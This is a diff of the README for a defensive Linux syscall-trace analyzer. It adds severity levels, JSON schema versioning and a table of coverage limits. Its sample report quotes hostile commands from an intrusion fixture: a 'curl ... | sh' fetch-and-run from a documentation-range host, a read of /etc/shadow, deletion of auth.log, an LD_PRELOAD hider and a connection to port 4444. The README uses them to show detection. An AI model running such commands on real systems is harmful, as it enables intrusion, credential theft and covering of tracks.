@@ -2,7 +2,7 @@
 
 [![CI](https://github.com/noahv10fox-byte/syscall-tracer/actions/workflows/ci.yml/badge.svg)](https://github.com/noahv10fox-byte/syscall-tracer/actions/workflows/ci.yml)
 [![License: MIT](https://img.shields.io/badge/license-MIT-blue.svg)](LICENSE)
-[![Python 3.10+](https://img.shields.io/badge/python-3.10%2B-blue.svg)](https://www.python.org/downloads/)
+[![Python 3.11+](https://img.shields.io/badge/python-3.11%2B-blue.svg)](https://www.python.org/downloads/)
 
 Defensive analysis for Linux syscall traces. Give it an `strace -f -tt -y` log
 (or a simple auditd log) and it tells you which process behaved like malware:
@@ -13,7 +13,7 @@ It is built for incident responders and sysadmins who already have a trace and
 need a fast, repeatable first pass. It is not an EDR, it does not hook the kernel
 and it does not block anything. It reads a file and reports evidence.
 
-- Python 3.10+, standard library plus PyYAML.
+- Python 3.11+, standard library plus PyYAML.
 - 18 declarative YAML rules with argument conditions and time windows.
 - Sliding-window engine, per-process score, per-thread grouping.
 - Exit code that fits a shell script or CI job.
@@ -46,6 +46,8 @@ syscall-tracer analyze trace.log
 syscall-tracer analyze trace.log --format json
 syscall-tracer analyze trace.log --format markdown
 syscall-tracer analyze trace.log --min-severity high
+syscall-tracer analyze trace.log --min-severity 3
+syscall-tracer analyze trace.log --min-severity alta
 syscall-tracer analyze trace.log --only-rule ST-008
 cat trace.log | syscall-tracer analyze -
 syscall-tracer --list-rules
@@ -60,71 +62,83 @@ Exit codes:
 
 | Code | Meaning |
 | ---- | ------- |
-| 0 | No findings, or findings below high severity |
-| 1 | At least one high-severity finding |
+| 0 | No findings, or no high or critical findings |
+| 1 | At least one high or critical finding |
 | 2 | Trace or rule file cannot be read, has no parsable syscall events, or was truncated by `--max-events` |
 
-Only high findings set exit code 1 on purpose. Medium and low findings still
-appear in the report and in the process score. `--min-severity high` hides
-medium and low findings before the scores and chains are built.
+Only high and critical findings set exit code 1 on purpose. Medium and low
+findings still appear in the report and in the process score. `--min-severity`
+hides findings below a level before the scores and chains are built. It accepts
+a number or a name:
+
+| Value | Name |
+| --- | --- |
+| 1 | `baja`, `low` |
+| 2 | `media`, `medium` |
+| 3 | `alta`, `high` |
+| 4 | `crítica`, `critical` |
+
+A custom rule can use `critical`. The bundled rules top out at `high`, so
+level 4 hides every bundled finding.
 
 `--format markdown` gives a short report for a ticket: the summary, one findings
 table per process and the chain of each process.
 
-## Example
+## Ejemplo real
 
 Two traces are in [`examples/`](examples/): a normal web server and a full
-intrusion. This is the real text output for the intrusion:
+intrusion. This is the real output for the intrusion fixture, copied from a run
+with this exact command:
 
 ```console
 $ syscall-tracer analyze examples/intrusion.trace
 syscall-tracer 0.2.1
 Trace:   examples/intrusion.trace (strace)
 Events:  16 | processes 1 | threads 1 | rules 18 | span 2023-11-14T22:15:00.100000Z -> 2023-11-14T22:15:05.200000Z
-Findings: 11 (high 8, medium 3, low 0)
+Findings: 11 (critical 0, high 8, medium 3, low 0)
 
 Findings
-[MEDIUM] ST-006 Shell spawned with a command | pid 7001 tid 7001 | 2023-11-14T22:15:00.100000Z
+[MEDIUM  ] ST-006 Shell spawned with a command | pid 7001 tid 7001 | 2023-11-14T22:15:00.100000Z
          paths=/bin/sh
          7001 1700000100.100000 execve("/bin/sh", ["/bin/sh", "-c", "curl -s http://203.0.113.9/stage2 | sh"], 0x7ffd3a1b2c30) = 0
 
-[HIGH  ] ST-001 Sensitive credential read | pid 7001 tid 7001 | 2023-11-14T22:15:00.200000Z
+[HIGH    ] ST-001 Sensitive credential read | pid 7001 tid 7001 | 2023-11-14T22:15:00.200000Z
          paths=/etc/shadow
          7001 1700000100.200000 openat(AT_FDCWD, "/etc/shadow", O_RDONLY) = 3</etc/shadow>
 
-[HIGH  ] ST-002 Configuration write under /etc | pid 7001 tid 7001 | 2023-11-14T22:15:01.000000Z
+[HIGH    ] ST-002 Configuration write under /etc | pid 7001 tid 7001 | 2023-11-14T22:15:01.000000Z
          paths=/etc/systemd/system/updater.service
          7001 1700000101.000000 openat(AT_FDCWD, "/etc/systemd/system/updater.service", O_WRONLY|O_CREAT|O_TRUNC, 0644) = 4</etc/systemd/system/updater.service>
 
-[HIGH  ] ST-017 systemd unit file written | pid 7001 tid 7001 | 2023-11-14T22:15:01.000000Z
+[HIGH    ] ST-017 systemd unit file written | pid 7001 tid 7001 | 2023-11-14T22:15:01.000000Z
          paths=/etc/systemd/system/updater.service
          7001 1700000101.000000 openat(AT_FDCWD, "/etc/systemd/system/updater.service", O_WRONLY|O_CREAT|O_TRUNC, 0644) = 4</etc/systemd/system/updater.service>
 
-[MEDIUM] ST-009 SUID or SGID bit set | pid 7001 tid 7001 | 2023-11-14T22:15:01.300000Z
+[MEDIUM  ] ST-009 SUID or SGID bit set | pid 7001 tid 7001 | 2023-11-14T22:15:01.300000Z
          paths=/tmp/.updater
          7001 1700000101.300000 chmod("/tmp/.updater", 04755) = 0
 
-[HIGH  ] ST-016 SSH authorized_keys write | pid 7001 tid 7001 | 2023-11-14T22:15:02.000000Z
+[HIGH    ] ST-016 SSH authorized_keys write | pid 7001 tid 7001 | 2023-11-14T22:15:02.000000Z
          paths=/home/deploy/.ssh/authorized_keys
          7001 1700000102.000000 openat(AT_FDCWD, "/home/deploy/.ssh/authorized_keys", O_WRONLY|O_APPEND) = 5</home/deploy/.ssh/authorized_keys>
 
-[HIGH  ] ST-014 Service persistence command | pid 7001 tid 7001 | 2023-11-14T22:15:03.000000Z
+[HIGH    ] ST-014 Service persistence command | pid 7001 tid 7001 | 2023-11-14T22:15:03.000000Z
          paths=/usr/bin/systemctl
          7001 1700000103.000000 execve("/usr/bin/systemctl", ["systemctl", "enable", "updater.service"], 0x7ffd3a1b2c30) = 0
 
-[HIGH  ] ST-013 Log or shell history deletion | pid 7001 tid 7001 | 2023-11-14T22:15:04.000000Z
+[HIGH    ] ST-013 Log or shell history deletion | pid 7001 tid 7001 | 2023-11-14T22:15:04.000000Z
          paths=/var/log/auth.log
          7001 1700000104.000000 unlink("/var/log/auth.log") = 0
 
-[HIGH  ] ST-018 LD_PRELOAD in the environment | pid 7001 tid 7001 | 2023-11-14T22:15:05.000000Z
+[HIGH    ] ST-018 LD_PRELOAD in the environment | pid 7001 tid 7001 | 2023-11-14T22:15:05.000000Z
          paths=/usr/bin/curl
          7001 1700000105.000000 execve("/usr/bin/curl", ["curl", "http://203.0.113.9/beacon"], ["PATH=/usr/bin", "LD_PRELOAD=/tmp/.hide.so"]) = 0
 
-[MEDIUM] ST-007 Outbound connection to an unusual port | pid 7001 tid 7001 | 2023-11-14T22:15:05.100000Z
+[MEDIUM  ] ST-007 Outbound connection to an unusual port | pid 7001 tid 7001 | 2023-11-14T22:15:05.100000Z
          ports=4444
          7001 1700000105.100000 connect(3, {sa_family=AF_INET, sin_port=htons(4444), sin_addr=inet_addr("203.0.113.9")}, 16) = 0
 
-[HIGH  ] ST-008 Outbound connection to a known C2 port | pid 7001 tid 7001 | 2023-11-14T22:15:05.100000Z
+[HIGH    ] ST-008 Outbound connection to a known C2 port | pid 7001 tid 7001 | 2023-11-14T22:15:05.100000Z
          ports=4444
          7001 1700000105.100000 connect(3, {sa_family=AF_INET, sin_port=htons(4444), sin_addr=inet_addr("203.0.113.9")}, 16) = 0
 
@@ -136,12 +150,16 @@ Process scores
   pid 7001    score 100/100 [high] findings 11 rules ST-001,ST-002,ST-006,ST-007,ST-008,ST-009,ST-013,ST-014,ST-016,ST-017,ST-018
 ```
 
-`--format json` returns the same data as a document with `summary`, `findings`,
-`chains` and `processes`. This is the real JSON output for the clean trace:
+`--format json` returns the same data as a document with `schema_version`,
+`summary`, `findings`, `chains` and `processes`. The schema version changes when
+the JSON shape changes, so a consumer can reject a document it does not know.
+This is the real JSON output for the clean trace:
 
-```json
+```console
+$ syscall-tracer analyze examples/clean.trace --format json
 {
   "tool": "syscall-tracer",
+  "schema_version": "1.0",
   "warnings": [],
   "trace": "examples/clean.trace",
   "format": "strace",
@@ -152,6 +170,7 @@ Process scores
     "threads": 1,
     "rules_loaded": 18,
     "findings": 0,
+    "critical": 0,
     "high": 0,
     "medium": 0,
     "low": 0,
@@ -255,7 +274,8 @@ threads of the same process.
    matches per process and per thread and drop them when they leave `within`.
    The engine keeps only active partial matches and findings, not the events.
 3. Each finding keeps its evidence lines. A process score is the sum of rule
-   weights (high 40, medium 15, low 5) plus 5 per extra distinct rule, capped at
+   weights (critical 60, high 40, medium 15, low 5) plus 5 per extra distinct
+   rule, capped at
    100. A single isolated finding counts 75%, so one event alone does not make a
    process look like a full intrusion. Bands: 70+ high, 30+ medium, above 0 low.
 4. Findings of one process become a time-ordered chain. Text output has a
@@ -291,13 +311,29 @@ x86_64 and aarch64 tables. An architecture outside those tables stays as
 grouped by audit id, so an auditd trace is read into memory as a whole; the
 line-by-line streaming applies to strace input.
 
+### What the rules do not cover
+
+The 18 rules work on syscall names, paths, ports and execve argv/env. They do
+not read file contents or kernel state. These areas are not covered, by design:
+
+| Area | Why it is not covered |
+| --- | --- |
+| Credential data exfiltration | Rules see the read path, not buffer contents or the later network payload. |
+| Encrypted C2 and DNS tunneling | The engine does not decode protocols or payloads; ports are the only network signal. |
+| Kernel modules and rootkits | A syscall trace starts at the syscall boundary. Hidden kernel state is invisible. |
+| Fileless code in memory (`memfd`, `mmap` with `PROT_EXEC`) | ST-010 needs a path on disk; anonymous memory has no path to match. |
+| Cross-process campaigns | Chains and scores are per process. The engine does not build a parent-child graph. |
+| Container and namespace escapes | The trace has no namespace IDs. Paths are strings from the traced process. |
+| Live blocking | The tool reads a file or stdin. It does not hook the kernel. |
+| auditd on other architectures | Only x86_64 and aarch64 tables are bundled. |
+
 ## Development
 
 ```console
 ruff check .
 ruff format --check .
 mypy src
-pytest --cov=syscall_tracer --cov-fail-under=90
+pytest --cov=syscall_tracer --cov-fail-under=93
 ```
 
 The suite has one trace per rule in `tests/traces/`, a clean trace that must
@@ -306,8 +342,8 @@ cases. `tests/test_real_traces.py` runs `strace -f -o` on a clean command and on
 a provoked one, and skips only when strace is not installed.
 `tests/test_large_trace.py` generates a 200,000-line trace and checks that the
 run finishes within a time and memory budget. CI runs the four commands on
-Python 3.10, 3.11 and 3.12, on Ubuntu 22.04 and Ubuntu 24.04, plus a real trace
-job on Ubuntu 22.04.
+Python 3.11, 3.12 and 3.13, on Ubuntu 22.04 and Ubuntu 24.04, plus a real trace
+job on Ubuntu 22.04. CodeQL runs on push, pull request and a weekly schedule.
 
 ## Topics
 
